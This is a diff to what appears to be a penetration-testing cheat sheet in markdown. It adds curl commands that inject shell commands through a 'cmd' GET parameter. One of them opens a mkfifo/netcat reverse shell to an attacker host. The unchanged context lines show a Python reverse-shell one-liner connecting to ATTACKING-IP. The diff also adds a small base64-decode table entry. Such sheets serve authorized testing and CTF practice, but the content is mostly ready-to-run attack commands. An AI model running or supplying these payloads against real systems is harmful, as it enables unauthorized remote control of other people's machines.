@@ -681,6 +681,13 @@ Run Python script and start a reverse shell at target machine (replace `ATTACKIN
 python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("ATTACKING-IP",9999));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
 ```
 
+If the command can be injected by GET parameter, try this one:
+```bash
+curl -s -v http://${TARGET}/assets/index.php -G --data-urlencode 'cmd=whoami' | base64 -d
+
+curl -s http://${TARGET}$/assets/index.php -G --data-urlencode 'cmd=rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|bash -i 2>&1|nc ${ATTACKER} 9999 >/tmp/f'
+```
+
 More reverse shell can be found here: https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet
 
 ## Windows
@@ -853,6 +860,12 @@ aws iam create-user
 ```
 
 # Cryptography
+
+## Useful Commands
+
+| Command | Description |
+|--|--|
+| `base64 -d` | Decode base 64 encoding. |
 
 ## Create and Use Self-signed Certificates
 
